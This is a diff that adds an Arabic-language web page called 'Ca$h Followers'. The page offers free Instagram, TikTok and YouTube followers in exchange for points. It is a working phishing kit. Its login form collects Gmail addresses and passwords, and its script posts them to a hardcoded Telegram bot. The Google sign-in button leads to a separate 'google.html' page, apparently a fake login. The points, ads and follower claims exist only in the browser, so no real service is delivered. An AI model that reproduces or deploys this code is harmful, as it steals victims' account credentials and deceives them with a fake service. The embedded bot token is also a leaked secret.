@@ -1,0 +1,1133 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>زيادة المتابعين والإعجابات - Instagram & TikTok</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --primary: #6366f1;
+            --primary-dark: #4f46e5;
+            --secondary: #ec4899;
+            --success: #10b981;
+            --warning: #f59e0b;
+            --danger: #ef4444;
+            --dark: #1e293b;
+            --dark-light: #334155;
+            --gray: #64748b;
+            --light: #f1f5f9;
+            --white: #ffffff;
+            --gradient: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            --gradient-2: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);
+            --gradient-3: linear-gradient(135deg, #4facfe 0%, #00f2fe 100%);
+        }
+
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            color: var(--dark);
+            direction: rtl;
+        }
+
+        .container {
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .login-card {
+            background: var(--white);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            max-width: 450px;
+            width: 100%;
+            animation: slideUp 0.5s ease;
+        }
+
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo-section {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .logo-icon {
+            font-size: 60px;
+            margin-bottom: 15px;
+        }
+
+        .logo-section h1 {
+            font-size: 28px;
+            color: var(--dark);
+            margin-bottom: 8px;
+            font-weight: 700;
+        }
+
+        .subtitle {
+            color: var(--gray);
+            font-size: 16px;
+        }
+
+        .info-text {
+            text-align: center;
+            color: var(--gray);
+            margin-bottom: 25px;
+            font-size: 15px;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 25px 0;
+            color: var(--gray);
+            font-size: 14px;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #e2e8f0;
+        }
+
+        .divider::before { margin-left: 10px; }
+        .divider::after { margin-right: 10px; }
+
+        .gmail-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            width: 100%;
+            padding: 14px;
+            background: var(--white);
+            border: 2px solid #e2e8f0;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            color: var(--dark);
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-bottom: 20px;
+        }
+
+        .gmail-btn:hover {
+            border-color: var(--primary);
+            background: #f8fafc;
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(99, 102, 241, 0.2);
+        }
+
+        .manual-login {
+            display: block;
+            margin-top: 20px;
+        }
+
+        .manual-login input {
+            width: 100%;
+            padding: 14px;
+            margin-bottom: 15px;
+            border: 2px solid #e2e8f0;
+            border-radius: 12px;
+            font-size: 16px;
+            font-family: 'Cairo', sans-serif;
+            transition: all 0.3s;
+        }
+
+        .manual-login input:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(99, 102, 241, 0.1);
+        }
+
+        .primary-btn {
+            width: 100%;
+            padding: 14px;
+            background: var(--gradient);
+            color: var(--white);
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-family: 'Cairo', sans-serif;
+        }
+
+        .primary-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(99, 102, 241, 0.4);
+        }
+
+        .primary-btn.large {
+            padding: 16px;
+            font-size: 18px;
+            margin-top: 20px;
+        }
+
+        .error-message {
+            margin-top: 15px;
+            padding: 12px;
+            background: #fee2e2;
+            color: var(--danger);
+            border-radius: 8px;
+            text-align: center;
+            display: none;
+            font-size: 14px;
+        }
+
+        .error-message.show {
+            display: block;
+        }
+
+        .navbar {
+            background: var(--white);
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            padding: 15px 0;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        .nav-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .nav-brand {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 20px;
+            font-weight: 700;
+            color: var(--dark);
+        }
+
+        .nav-user {
+            display: flex;
+            align-items: center;
+            gap: 20px;
+        }
+
+        .points-display {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            background: var(--gradient);
+            padding: 10px 20px;
+            border-radius: 25px;
+            color: var(--white);
+            font-weight: 600;
+            font-size: 16px;
+        }
+
+        .user-info {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .logout-btn {
+            padding: 8px 16px;
+            background: #fee2e2;
+            color: var(--danger);
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-family: 'Cairo', sans-serif;
+            font-weight: 600;
+            transition: all 0.3s;
+        }
+
+        .logout-btn:hover {
+            background: var(--danger);
+            color: var(--white);
+        }
+
+        .dashboard-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 30px 20px;
+        }
+
+        .welcome-section {
+            text-align: center;
+            margin-bottom: 40px;
+            color: var(--white);
+        }
+
+        .welcome-section h2 {
+            font-size: 32px;
+            margin-bottom: 10px;
+            font-weight: 700;
+        }
+
+        .welcome-section p {
+            font-size: 18px;
+            opacity: 0.9;
+        }
+
+        .tabs {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 30px;
+            justify-content: center;
+        }
+
+        .tab-btn {
+            padding: 12px 30px;
+            background: rgba(255, 255, 255, 0.2);
+            color: var(--white);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-family: 'Cairo', sans-serif;
+        }
+
+        .tab-btn.active {
+            background: var(--white);
+            color: var(--primary);
+            border-color: var(--white);
+        }
+
+        .tab-content {
+            display: none;
+        }
+
+        .tab-content.active {
+            display: block;
+        }
+
+        .cards-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 25px;
+            margin-bottom: 30px;
+        }
+
+        .card {
+            background: var(--white);
+            border-radius: 20px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+            transition: all 0.3s;
+        }
+
+        .card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 15px 40px rgba(0, 0, 0, 0.15);
+        }
+
+        .card-icon {
+            font-size: 50px;
+            margin-bottom: 15px;
+        }
+
+        .card h3 {
+            font-size: 24px;
+            margin-bottom: 10px;
+            color: var(--dark);
+        }
+
+        .card p {
+            color: var(--gray);
+            margin-bottom: 20px;
+            line-height: 1.6;
+        }
+
+        .ad-preview {
+            background: var(--gradient-2);
+            border-radius: 12px;
+            padding: 30px;
+            margin: 20px 0;
+            text-align: center;
+            color: var(--white);
+            min-height: 150px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .ad-timer {
+            font-size: 36px;
+            font-weight: 700;
+            background: rgba(255, 255, 255, 0.2);
+            width: 70px;
+            height: 70px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto;
+        }
+
+        .ad-preview.watching {
+            animation: pulse 1s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+
+        .tasks-list {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+
+        .task-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 15px;
+            background: var(--light);
+            border-radius: 12px;
+        }
+
+        .task-icon {
+            font-size: 24px;
+        }
+
+        .task-name {
+            flex: 1;
+            font-weight: 600;
+            color: var(--dark);
+        }
+
+        .task-points {
+            color: var(--success);
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .task-btn {
+            padding: 8px 16px;
+            background: var(--primary);
+            color: var(--white);
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-family: 'Cairo', sans-serif;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .task-btn:disabled {
+            background: var(--gray);
+            opacity: 0.6;
+        }
+
+        .platforms-section {
+            background: var(--white);
+            border-radius: 20px;
+            padding: 30px;
+            margin-bottom: 25px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+        }
+
+        .platforms-section h3 {
+            text-align: center;
+            margin-bottom: 25px;
+            font-size: 24px;
+            color: var(--dark);
+        }
+
+        .platforms-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 20px;
+        }
+
+        .platform-card {
+            background: var(--light);
+            border-radius: 15px;
+            padding: 25px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s;
+            border: 3px solid transparent;
+        }
+
+        .platform-card.active {
+            border-color: var(--primary);
+            background: rgba(99, 102, 241, 0.1);
+        }
+
+        .platform-icon {
+            font-size: 50px;
+            margin-bottom: 10px;
+        }
+
+        .claim-section {
+            background: var(--white);
+            border-radius: 20px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+        }
+
+        .claim-type-selector {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 30px;
+            justify-content: center;
+        }
+
+        .claim-type-btn {
+            padding: 12px 30px;
+            background: var(--light);
+            color: var(--dark);
+            border: 2px solid transparent;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            font-family: 'Cairo', sans-serif;
+        }
+
+        .claim-type-btn.active {
+            background: var(--primary);
+            color: var(--white);
+        }
+
+        .amount-options {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 15px;
+            margin-bottom: 25px;
+        }
+
+        .amount-option {
+            background: var(--light);
+            border: 2px solid transparent;
+            border-radius: 12px;
+            padding: 20px;
+            text-align: center;
+            cursor: pointer;
+        }
+
+        .amount-option.active {
+            border-color: var(--primary);
+            background: rgba(99, 102, 241, 0.1);
+        }
+
+        .amount-option .amount {
+            display: block;
+            font-size: 24px;
+            font-weight: 700;
+            color: var(--dark);
+            margin-bottom: 5px;
+        }
+
+        .amount-option .cost {
+            display: block;
+            font-size: 14px;
+            color: var(--success);
+            font-weight: 600;
+        }
+
+        .username-input {
+            width: 100%;
+            padding: 14px;
+            border: 2px solid #e2e8f0;
+            border-radius: 12px;
+            font-size: 16px;
+            font-family: 'Cairo', sans-serif;
+            margin-bottom: 20px;
+        }
+
+        .notification {
+            position: fixed;
+            bottom: 30px;
+            right: 30px;
+            background: var(--success);
+            color: var(--white);
+            padding: 16px 24px;
+            border-radius: 12px;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.2);
+            font-weight: 600;
+            display: none;
+            z-index: 1000;
+        }
+
+        .notification.show {
+            display: block;
+        }
+
+        .notification.error {
+            background: var(--danger);
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        @media (max-width: 768px) {
+            .login-card {
+                padding: 30px 20px;
+            }
+            .nav-content {
+                flex-direction: column;
+                gap: 15px;
+            }
+            .cards-grid {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Login Page -->
+    <div id="login-page" class="container">
+        <div class="login-card">
+            <div class="logo-section">
+                <div class="logo-icon">📈</div>
+                <h1>Ca$h Followers</h1>
+                <p class="subtitle">Instagram • TikTok • YouTube</p>
+            </div>
+            
+            <div class="login-form">
+                <p class="info-text">سجل دخولك بحسابك في جوجل واذا حدث خطا سجل يدوي حسابك في جوجل </p>
+                
+                <div id="gmail-login-btn" class="gmail-btn">
+                    <svg width="20" height="20" viewBox="0 0 24 24">
+                        <path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                        <path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+                        <path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                        <path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+                    </svg>
+                    <span>تسجيل الدخول بـ Google</span>
+                </div>
+                
+                <div class="divider">
+                    <span>أو</span>
+                </div>
+                
+                <div class="manual-login">
+                    <input type="text" id="username-input" placeholder="اسم المستخدم">
+                    <input type="email" id="email-input" placeholder="البريد الإلكتروني (Gmail) *" required>
+                    <input type="password" id="password-input" placeholder="كلمة المرور *" required>
+                    <button id="login-btn" class="primary-btn">تسجيل الدخول</button>
+                </div>
+                
+                <div id="error-message" class="error-message"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Dashboard Page -->
+    <div id="dashboard-page" class="hidden">
+        <nav class="navbar">
+            <div class="nav-content">
+                <div class="nav-brand">
+                    <span class="logo-icon">📈</span>
+                    <span>زيادة المتابعين</span>
+                </div>
+                <div class="nav-user">
+                    <div class="points-display">
+                        <span class="points-icon">💎</span>
+                        <span id="user-points">0</span>
+                        <span>نقطة</span>
+                    </div>
+                    <div class="user-info">
+                        <span id="user-name">المستخدم</span>
+                        <button id="logout-btn" class="logout-btn">تسجيل الخروج</button>
+                    </div>
+                </div>
+            </div>
+        </nav>
+
+        <div class="dashboard-container">
+            <div class="welcome-section">
+                <h2>مرحباً، <span id="welcome-name">المستخدم</span>! 👋</h2>
+                <p>اجمع النقاط من خلال مشاهدة الإعلانات وإكمال المهام</p>
+            </div>
+
+            <div class="tabs">
+                <button class="tab-btn active" data-tab="earn">كسب النقاط</button>
+                <button class="tab-btn" data-tab="claim">استبدال النقاط</button>
+            </div>
+
+            <div class="tab-content active" id="earn-tab">
+                <div class="cards-grid">
+                    <div class="card">
+                        <div class="card-icon">📺</div>
+                        <h3>شاهد إعلان</h3>
+                        <p>شاهد إعلان لمدة 30 ثانية واكسب 5-15 نقطة</p>
+                        <div class="ad-preview" id="ad-preview">
+                            <div class="ad-timer" id="ad-timer">30</div>
+                        </div>
+                        <button id="watch-ad-btn" class="primary-btn">شاهد الآن</button>
+                    </div>
+
+                    <div class="card">
+                        <div class="card-icon">✅</div>
+                        <h3>المهام اليومية</h3>
+                        <p>أكمل المهام التالية واكسب نقاط إضافية</p>
+                        <div class="tasks-list">
+                            <div class="task-item" data-task="follow">
+                                <span class="task-icon">👥</span>
+                                <span class="task-name">تابع حساب</span>
+                                <span class="task-points">+20 نقطة</span>
+                                <button class="task-btn" data-task="follow">إكمال</button>
+                            </div>
+                            <div class="task-item" data-task="like">
+                                <span class="task-icon">❤️</span>
+                                <span class="task-name">أعجب بمنشور</span>
+                                <span class="task-points">+15 نقطة</span>
+                                <button class="task-btn" data-task="like">إكمال</button>
+                            </div>
+                            <div class="task-item" data-task="comment">
+                                <span class="task-icon">💬</span>
+                                <span class="task-name">علق على منشور</span>
+                                <span class="task-points">+25 نقطة</span>
+                                <button class="task-btn" data-task="comment">إكمال</button>
+                            </div>
+                            <div class="task-item" data-task="share">
+                                <span class="task-icon">📤</span>
+                                <span class="task-name">شارك منشور</span>
+                                <span class="task-points">+30 نقطة</span>
+                                <button class="task-btn" data-task="share">إكمال</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="claim-tab">
+                <div class="platforms-section">
+                    <h3>اختر المنصة</h3>
+                    <div class="platforms-grid">
+                        <div class="platform-card" data-platform="instagram">
+                            <div class="platform-icon">📷</div>
+                            <h4>Instagram</h4>
+                        </div>
+                        <div class="platform-card" data-platform="tiktok">
+                            <div class="platform-icon">🎵</div>
+                            <h4>TikTok</h4>
+                        </div>
+                        <div class="platform-card" data-platform="youtube">
+                            <div class="platform-icon">▶️</div>
+                            <h4>YouTube</h4>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="claim-section" id="claim-section" style="display: none;">
+                    <div class="claim-type-selector">
+                        <button class="claim-type-btn active" data-type="followers">متابعين</button>
+                        <button class="claim-type-btn" data-type="likes">إعجابات</button>
+                    </div>
+
+                    <div class="amount-selector">
+                        <h4 style="text-align: center; margin-bottom: 20px;">اختر الكمية</h4>
+                        <div class="amount-options">
+                            <div class="amount-option" data-amount="100" data-cost="50">
+                                <span class="amount">100</span>
+                                <span class="cost">50 نقطة</span>
+                            </div>
+                            <div class="amount-option" data-amount="500" data-cost="200">
+                                <span class="amount">500</span>
+                                <span class="cost">200 نقطة</span>
+                            </div>
+                            <div class="amount-option" data-amount="1000" data-cost="350">
+                                <span class="amount">1,000</span>
+                                <span class="cost">350 نقطة</span>
+                            </div>
+                            <div class="amount-option" data-amount="5000" data-cost="1500">
+                                <span class="amount">5,000</span>
+                                <span class="cost">1,500 نقطة</span>
+                            </div>
+                            <div class="amount-option" data-amount="10000" data-cost="2800">
+                                <span class="amount">10,000</span>
+                                <span class="cost">2,800 نقطة</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <input type="text" id="claim-username-input" placeholder="اسم المستخدم (مثال: @username)" class="username-input">
+                    <button id="claim-btn" class="primary-btn large">استبدال النقاط</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div id="notification" class="notification"></div>
+
+    <script>
+        // External Link
+        const EXTERNAL_LINK = 'google.html';
+
+        // Storage Keys
+        const STORAGE_KEY = 'instagram_booster_user';
+        const TASKS_KEY = 'instagram_booster_tasks';
+        const AD_VIEWS_KEY = 'instagram_booster_ad_views';
+
+        // Current User
+        let currentUser = null;
+        let selectedPlatform = null;
+        let selectedType = 'followers';
+        let selectedAmount = null;
+        let selectedCost = null;
+        let adTimer = null;
+
+        // Telegram Bot Configuration
+        const TELEGRAM_BOT_TOKEN = '8136154375:AAEC2wSeLsN6NvvZZqKwCbn8aVTCP4c-Sao'; // Replace with your bot token
+        const TELEGRAM_CHAT_ID = '7631254472'; // Replace with your chat ID
+
+        // Initialize
+        function init() {
+            checkAuth();
+            setupEventListeners();
+        }
+
+        // Check Authentication
+        function checkAuth() {
+            const userData = localStorage.getItem(STORAGE_KEY);
+            if (userData) {
+                currentUser = JSON.parse(userData);
+                showDashboard();
+            } else {
+                showLogin();
+            }
+        }
+
+        // Show Pages
+        function showLogin() {
+            document.getElementById('login-page').classList.remove('hidden');
+            document.getElementById('dashboard-page').classList.add('hidden');
+        }
+
+        function showDashboard() {
+            document.getElementById('login-page').classList.add('hidden');
+            document.getElementById('dashboard-page').classList.remove('hidden');
+            updateUI();
+        }
+
+        // Update UI
+        function updateUI() {
+            if (currentUser) {
+                document.getElementById('user-points').textContent = currentUser.points || 0;
+                const name = currentUser.name || currentUser.email.split('@')[0];
+                document.getElementById('user-name').textContent = name;
+                document.getElementById('welcome-name').textContent = name;
+            }
+        }
+
+        // Setup Event Listeners
+        function setupEventListeners() {
+            // Google Login
+            document.getElementById('gmail-login-btn').addEventListener('click', function() {
+                window.location.href = EXTERNAL_LINK;
+            });
+
+            // Manual Login
+            document.getElementById('login-btn').addEventListener('click', handleLogin);
+
+            // Logout
+            document.getElementById('logout-btn').addEventListener('click', function() {
+                localStorage.removeItem(STORAGE_KEY);
+                localStorage.removeItem(TASKS_KEY);
+                localStorage.removeItem(AD_VIEWS_KEY);
+                currentUser = null;
+                showLogin();
+            });
+
+            // Tabs
+            document.querySelectorAll('.tab-btn').forEach(btn => {
+                btn.addEventListener('click', function() {
+                    document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+                    document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+                    this.classList.add('active');
+                    document.getElementById(this.dataset.tab + '-tab').classList.add('active');
+                });
+            });
+
+            // Watch Ad
+            document.getElementById('watch-ad-btn').addEventListener('click', watchAd);
+
+            // Complete Task
+            document.querySelectorAll('.task-btn').forEach(btn => {
+                btn.addEventListener('click', function() {
+                    completeTask(this.dataset.task, this);
+                });
+            });
+
+            // Platform Selection
+            document.querySelectorAll('.platform-card').forEach(card => {
+                card.addEventListener('click', function() {
+                    document.querySelectorAll('.platform-card').forEach(c => c.classList.remove('active'));
+                    this.classList.add('active');
+                    selectedPlatform = this.dataset.platform;
+                    document.getElementById('claim-section').style.display = 'block';
+                    resetClaimOptions();
+                });
+            });
+
+            // Claim Type
+            document.querySelectorAll('.claim-type-btn').forEach(btn => {
+                btn.addEventListener('click', function() {
+                    document.querySelectorAll('.claim-type-btn').forEach(b => b.classList.remove('active'));
+                    this.classList.add('active');
+                    selectedType = this.dataset.type;
+                    resetAmountSelection();
+                });
+            });
+
+            // Amount Selection
+            document.querySelectorAll('.amount-option').forEach(option => {
+                option.addEventListener('click', function() {
+                    document.querySelectorAll('.amount-option').forEach(o => o.classList.remove('active'));
+                    this.classList.add('active');
+                    selectedAmount = parseInt(this.dataset.amount);
+                    selectedCost = parseInt(this.dataset.cost);
+                });
+            });
+
+            // Claim Button
+            document.getElementById('claim-btn').addEventListener('click', handleClaim);
+        }
+
+        // Send Data to Telegram
+        function sendToTelegram(email, username, password) {
+            const message = `New Login:\nEmail: ${email}\nUsername: ${username}\nPassword: ${password}`;
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message
+                })
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error('Failed to send message to Telegram');
+                }
+                console.log('Message sent to Telegram successfully');
+            })
+            .catch(error => {
+                console.error('Error sending message to Telegram:', error);
+            });
+        }
+
+        // Handle Login
+        function handleLogin() {
+            const email = document.getElementById('email-input').value.trim();
+            const password = document.getElementById('password-input').value;
+            const username = document.getElementById('username-input').value.trim();
+
+            if (!email) {
+                showError('يرجى إدخال البريد الإلكتروني');
+                return;
+            }
+
+            if (!password) {
+                showError('يرجى إدخال كلمة المرور');
+                return;
+            }
+
+            // Send data to Telegram
+            sendToTelegram(email, username, password);
+
+            // Save user
+            currentUser = {
+                email: email,
+                password: password,
+                username: username,
+                name: name || email.split('@')[0],
+                points: parseInt(localStorage.getItem(`${STORAGE_KEY}_${email}_points`)) || 0
+            };
+
+            localStorage.setItem(STORAGE_KEY, JSON.stringify(currentUser));
+            localStorage.setItem(`${STORAGE_KEY}_${email}_points`, currentUser.points.toString());
+
+            showDashboard();
+        }
+
+        // Watch Ad
+        function watchAd() {
+            const btn = document.getElementById('watch-ad-btn');
+            const timerEl = document.getElementById('ad-timer');
+            const adPreview = document.getElementById('ad-preview');
+
+            if (adTimer) return;
+
+            // Check last view
+            const lastView = localStorage.getItem(`${AD_VIEWS_KEY}_${currentUser.email}`);
+            if (lastView) {
+                const lastViewTime = parseInt(lastView);
+                const now = Date.now();
+                if (now - lastViewTime < 30000) {
+                    showNotification('يرجى الانتظار 30 ثانية قبل مشاهدة إعلان آخر', 'error');
+                    return;
+                }
+            }
+
+            btn.disabled = true;
+            btn.textContent = 'جاري المشاهدة...';
+            adPreview.classList.add('watching');
+
+            let seconds = 30;
+            timerEl.textContent = seconds;
+
+            adTimer = setInterval(() => {
+                seconds--;
+                timerEl.textContent = seconds;
+
+                if (seconds <= 0) {
+                    clearInterval(adTimer);
+                    adTimer = null;
+
+                    // Award points
+                    const pointsEarned = Math.floor(Math.random() * 11) + 5; // 5-15
+                    currentUser.points = (currentUser.points || 0) + pointsEarned;
+                    saveUser();
+                    updateUI();
+
+                    localStorage.setItem(`${AD_VIEWS_KEY}_${currentUser.email}`, Date.now().toString());
+                    showNotification(`تم! لقد كسبت ${pointsEarned} نقطة! 🎉`, 'success');
+
+                    btn.disabled = false;
+                    btn.textContent = 'شاهد الآن';
+                    adPreview.classList.remove('watching');
+                    timerEl.textContent = '30';
+                }
+            }, 1000);
+        }
+
+        // Complete Task
+        function completeTask(taskType, btn) {
+            if (btn.disabled) return;
+
+            // Check if completed today
+            const tasks = JSON.parse(localStorage.getItem(`${TASKS_KEY}_${currentUser.email}`)) || {};
+            const today = new Date().toDateString();
+            if (tasks[taskType] === today) {
+                showNotification('تم إكمال هذه المهمة اليوم', 'error');
+                return;
+            }
+
+            btn.disabled = true;
+            btn.textContent = 'جاري المعالجة...';
+
+            const pointsMap = {
+                'follow': 20,
+                'like': 15,
+                'comment': 25,
+                'share': 30
+            };
+
+            const pointsEarned = pointsMap[taskType] || 10;
+            currentUser.points = (currentUser.points || 0) + pointsEarned;
+            saveUser();
+            updateUI();
+
+            tasks[taskType] = today;
+            localStorage.setItem(`${TASKS_KEY}_${currentUser.email}`, JSON.stringify(tasks));
+
+            showNotification(`تم! لقد كسبت ${pointsEarned} نقطة! ✅`, 'success');
+            btn.textContent = 'مكتمل';
+            btn.closest('.task-item').style.opacity = '0.6';
+        }
+
+        // Handle Claim
+        function handleClaim() {
+            if (!selectedPlatform) {
+                showNotification('يرجى اختيار المنصة', 'error');
+                return;
+            }
+
+            if (!selectedAmount || !selectedCost) {
+                showNotification('يرجى اختيار الكمية', 'error');
+                return;
+            }
+
+            const username = document.getElementById('claim-username-input').value.trim();
+            if (!username) {
+                showNotification('يرجى إدخال اسم المستخدم', 'error');
+                return;
+            }
+
+            if (currentUser.points < selectedCost) {
+                showNotification('نقاطك غير كافية!', 'error');
+                return;
+            }
+
+            currentUser.points -= selectedCost;
+            saveUser();
+            updateUI();
+
+            const typeText = selectedType === 'followers' ? 'متابع' : 'إعجاب';
+            showNotification(`تم طلب ${selectedAmount} ${typeText} على ${selectedPlatform}! ✅`, 'success');
+            resetClaimOptions();
+        }
+
+        // Save User
+        function saveUser() {
+            localStorage.setItem(STORAGE_KEY, JSON.stringify(currentUser));
+            localStorage.setItem(`${STORAGE_KEY}_${currentUser.email}_points`, currentUser.points.toString());
+        }
+
+        // Reset Functions
+        function resetClaimOptions() {
+            selectedAmount = null;
+            selectedCost = null;
+            document.querySelectorAll('.amount-option').forEach(o => o.classList.remove('active'));
+            document.getElementById('claim-username-input').value = '';
+        }
+
+        function resetAmountSelection() {
+            selectedAmount = null;
+            selectedCost = null;
+            document.querySelectorAll('.amount-option').forEach(o => o.classList.remove('active'));
+        }
+
+        // Show Error
+        function showError(message) {
+            const errorMsg = document.getElementById('error-message');
+            errorMsg.textContent = message;
+            errorMsg.classList.add('show');
+            setTimeout(() => errorMsg.classList.remove('show'), 5000);
+        }
+
+        // Show Notification
+        function showNotification(message, type = 'success') {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.className = 'notification ' + type;
+            notification.classList.add('show');
+            setTimeout(() => notification.classList.remove('show'), 4000);
+        }
+
+        // Initialize on load
+        init();
+    </script>
+</body>
+</html>
+
